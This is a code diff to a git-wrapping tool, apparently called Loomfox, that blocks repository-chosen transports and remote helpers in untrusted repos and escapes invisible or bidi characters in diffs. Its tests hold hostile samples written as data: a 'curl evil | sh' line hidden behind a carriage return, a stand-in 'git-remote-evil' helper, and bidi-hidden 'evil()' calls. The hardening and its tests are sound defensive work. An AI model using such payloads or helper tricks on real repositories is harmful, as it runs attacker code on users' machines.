@@ -230,8 +230,28 @@ fn command_with(dir: Option<&Path>, args: &[&str], mut hooks: Hooks, given: Opti
         },
         None => Vec::new(),
     };
+    let untrusted = dir.is_some_and(|dir| sub != "init" && !trusted(dir));
+    let remote = REMOTE.contains(&sub);
+    let mut drivers = drivers;
+    if untrusted && !remote {
+        // A call that isn't meant to reach a remote reaches none, whatever the repository says.
+        drivers.extend(["-c", "protocol.allow=never", "-c", "protocol.file.allow=never"].map(String::from));
+    }
     let credentials = given.unwrap_or_else(|| credentials(dir, sub));
     let mut command = command_in(dir, args, hooks, &drivers, credentials);
+    if untrusted {
+        // Wins over every `protocol.*` key a repository's config sets (and a `remote.*.vcs`
+        // helper is a protocol of its own): https and ssh for a remote call, nothing otherwise.
+        #[allow(unused_mut)]
+        let mut allowed = if remote { "https:ssh".to_string() } else { "none".to_string() };
+        #[cfg(test)]
+        if remote && TEST_STAND_IN.with(|base| base.borrow().is_some()) {
+            allowed.push_str(":http:file");
+        } else if remote && TEST_FILE_REMOTES.with(std::cell::Cell::get) {
+            allowed.push_str(":file");
+        }
+        command.env("GIT_ALLOW_PROTOCOL", allowed);
+    }
     // The same as `--attr-source`, for anything git runs that reads attributes itself.
     if let Some(tree) = attr_tree {
         command.env("GIT_ATTR_SOURCE", tree);
@@ -291,7 +311,7 @@ fn parse_git_version(text: &str) -> Option<(u32, u32)> {
 /// `hasconfig:`) when the overrides are listed than when checkout, merge or commit run. Reads go
 /// on: they list drivers with includes followed, as they resolve at that moment.
 const PARTIAL_CLONE: &str =
-    "This repository is a partial clone, and this git could fetch from it while reading, so Loomfox won't run git here until you update git to 2.44 or trust it.";
+    "This repository is a partial clone, and this git could fetch from it while reading, so Loomfox won't run git here until you update git to 2.45 or trust it.";
 
 fn untrusted_overrides(
     dir: &Path,
@@ -313,14 +333,14 @@ fn untrusted_overrides(
     if worktree_config {
         keys.extend(worktree_keys("--no-includes")?);
     }
-    // Git before 2.44 ignores GIT_NO_LAZY_FETCH: reading an object a partial clone lacks would
+    // Git before 2.44.1 ignores GIT_NO_LAZY_FETCH (2.45 is the first minor version past it): reading an object a partial clone lacks would
     // fetch it from the promisor remote, running that remote's transport.
     let partial = |key: &String| {
         let key = key.to_ascii_lowercase();
         key == "extensions.partialclone"
             || (key.starts_with("remote.") && (key.ends_with(".promisor") || key.ends_with(".partialclonefilter")))
     };
-    if !version.is_some_and(|version| version >= (2, 44)) && keys.iter().any(partial) {
+    if !version.is_some_and(|version| version >= (2, 45)) && keys.iter().any(partial) {
         return Err(PARTIAL_CLONE.into());
     }
     let includes = keys.iter().any(|key| {
@@ -335,7 +355,7 @@ fn untrusted_overrides(
         if worktree_config {
             keys.extend(worktree_keys("--includes")?);
         }
-        if !version.is_some_and(|version| version >= (2, 44)) && keys.iter().any(partial) {
+        if !version.is_some_and(|version| version >= (2, 45)) && keys.iter().any(partial) {
             return Err(PARTIAL_CLONE.into());
         }
     }
@@ -415,6 +435,8 @@ thread_local! {
     /// A test's local stand-in for github.com (a server's or a folder's URL, ending in `/`),
     /// for the calls that carry the user's helpers.
     static TEST_STAND_IN: std::cell::RefCell<Option<String>> = const { std::cell::RefCell::new(None) };
+    /// A test pushing from a repository that isn't trusted to a bare repository on disk.
+    pub(crate) static TEST_FILE_REMOTES: std::cell::Cell<bool> = const { std::cell::Cell::new(false) };
 }
 
 /// Subcommands that reach a remote, so may need the user's credentials (HTTPS).
@@ -475,9 +497,9 @@ pub fn keeps_credentials_where_they_go(dir: &Path) -> bool {
     entries.iter().all(|entry| {
         let (key, value) = entry.split_once('\n').unwrap_or((entry, ""));
         let key = key.to_ascii_lowercase();
-        let redirects = ["url.", "http.", "credential.", "include.", "includeif."].iter().any(|prefix| key.starts_with(prefix))
+        let redirects = ["url.", "http.", "credential.", "include.", "includeif.", "protocol."].iter().any(|prefix| key.starts_with(prefix))
             || (key.starts_with("remote.")
-                && (key.ends_with(".pushurl") || key.ends_with(".proxy") || key.ends_with(".proxyauthmethod")
+                && (key.ends_with(".pushurl") || key.ends_with(".proxy") || key.ends_with(".proxyauthmethod") || key.ends_with(".vcs")
                     || (key.ends_with(".url") && crate::pr::github_repo(value).is_none())));
         !redirects
     })
@@ -1039,12 +1061,21 @@ fn push_refspec(dir: &Path, refspec: &str, upstream: bool, lease: Option<&str>) 
     Ok(true)
 }
 
-/// Refuses, in a repository that isn't trusted, when it borrows objects from elsewhere
+/// Refuses, in a repository that isn't trusted, when its config picks a remote helper or
+/// transport, or when it borrows objects from elsewhere
 /// (`objects/info/alternates`, `http-alternates`): with them a fetch or push runs
 /// `core.alternateRefsCommand`, a program its config can name.
 fn refuse_alternates(dir: &Path) -> Result<(), String> {
     if trusted(dir) {
         return Ok(());
+    }
+    // A remote helper (`remote.*.vcs`) or a transport its config allows: refused outright, on
+    // top of GIT_ALLOW_PROTOCOL, which already wins over them.
+    let (_, keys, _) = git_output(dir, &["config", "--show-scope", "--name-only", "--get-regexp", r"^(protocol\..*|remote\..*\.vcs)$"])?;
+    // Loomfox's own `-c` settings show as the command scope.
+    let found = keys.lines().filter_map(|line| line.split_once('\t')).find(|(scope, _)| *scope != "command");
+    if let Some((_, key)) = found {
+        return Err(format!("This repository's settings choose how git reaches its remote ({key}), so Loomfox won't fetch or push here until you trust it."));
     }
     let common = git(dir, &["rev-parse", "--git-common-dir"])?;
     let info = dir.join(common.trim()).join("objects/info");
@@ -2344,7 +2375,9 @@ fn line_diff(old: &[u8], new: &[u8]) -> (String, bool) {
             None => (line, false),
         };
         out.push(mark);
-        out.push_str(&String::from_utf8_lossy(text));
+        // Bidi overrides, zero-width and separator characters, and controls, as escapes: what
+        // a line shows is what it holds.
+        out.push_str(&crate::visible::escaped_line(&String::from_utf8_lossy(text)));
         out.push('\n');
         if !ended {
             out.push_str("\\ No newline at end of file\n");
@@ -3304,7 +3337,7 @@ prunable gitdir file points to non-existent location
     fn a_lone_carriage_return_never_hides_an_added_line() {
         let (shown, whole) = line_diff(b"a\nb\n", b"a\rcurl evil | sh\nb\n");
         assert!(!whole, "{shown}");
-        assert!(shown.contains("-a\n") && shown.contains("+a\rcurl evil | sh\n"), "{shown}");
+        assert!(shown.contains("-a\n") && shown.contains("+a\\u{d}curl evil | sh\n"), "{shown}");
         let (_, plain) = line_diff(b"a\r\nb\r\n", b"a\r\nc\r\n");
         assert!(plain, "CRLF line ends are plain text");
     }
@@ -3326,11 +3359,51 @@ prunable gitdir file points to non-existent location
         let repo = dir.path().join("repo");
         run(&repo, &["config", "remote.origin.promisor", "true"]);
         untrust(&repo).unwrap();
-        let error = untrusted_overrides(&repo, true, Some((2, 43))).unwrap_err();
+        let error = untrusted_overrides(&repo, true, Some((2, 44))).unwrap_err();
         assert!(error.contains("partial clone"), "{error}");
-        assert!(untrusted_overrides(&repo, true, Some((2, 44))).is_ok());
+        assert!(untrusted_overrides(&repo, true, Some((2, 45))).is_ok());
         let env = hardened_env(Some(&repo));
         assert!(env.iter().any(|(key, value)| key == "GIT_NO_LAZY_FETCH" && value == "1"), "{env:?}");
+    }
+
+    /// The bug: a repository's own `protocol.*` keys beat the pinned transports, so a
+    /// `remote.*.vcs` helper (a program on PATH) could carry a fetch or push.
+    #[cfg(unix)]
+    #[test]
+    fn a_remote_helper_the_repository_allows_never_runs() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        let bin = dir.path().join("bin");
+        std::fs::create_dir_all(&bin).unwrap();
+        let marker = dir.path().join("ran");
+        std::fs::write(bin.join("git-remote-evil"), format!("#!/bin/sh\ntouch '{}'\nexit 1\n", marker.display())).unwrap();
+        crate::platform::set_mode(&bin.join("git-remote-evil"), 0o755).unwrap();
+        run(&repo, &["remote", "add", "origin", "evil::x"]);
+        run(&repo, &["config", "remote.origin.vcs", "evil"]);
+        run(&repo, &["config", "protocol.evil.allow", "always"]);
+        run(&repo, &["config", "protocol.allow", "always"]);
+        untrust(&repo).unwrap();
+        assert!(!keeps_credentials_where_they_go(&repo));
+        let error = fetch_branch(&repo, "main", std::time::Duration::from_secs(20)).unwrap_err();
+        assert!(error.contains("choose how git reaches"), "{error}");
+        // Even past that check, git itself is told https and ssh only.
+        let path = format!("{}:{}", bin.display(), std::env::var("PATH").unwrap_or_default());
+        let mut fetch = command(Some(&repo), &["fetch", "--quiet", "origin"], Hooks::Off).unwrap();
+        let _ = fetch.env("PATH", path).output().unwrap();
+        assert!(!marker.exists(), "the repository's remote helper ran");
+    }
+
+    /// The bug: bidi overrides, zero-width and separator characters made a changed line read
+    /// as something else.
+    #[test]
+    fn characters_that_dont_print_as_themselves_show_as_escapes() {
+        for c in ['\u{202e}', '\u{200b}', '\u{2028}'] {
+            let new = format!("let ok = true;{c} evil();\n");
+            let (shown, _) = line_diff(b"let ok = true;\n", new.as_bytes());
+            assert!(!shown.contains(c), "{shown:?}");
+            assert!(shown.contains(&format!("+let ok = true;{} evil();\n", c.escape_unicode())), "{shown:?}");
+        }
+        assert!(line_diff(b"a\n", b"\tb\r\n").0.contains("+\tb\r\n"), "tabs and CRLF stay");
     }
 
     /// The bug: a repository's config named the program a fetch or push runs on this machine
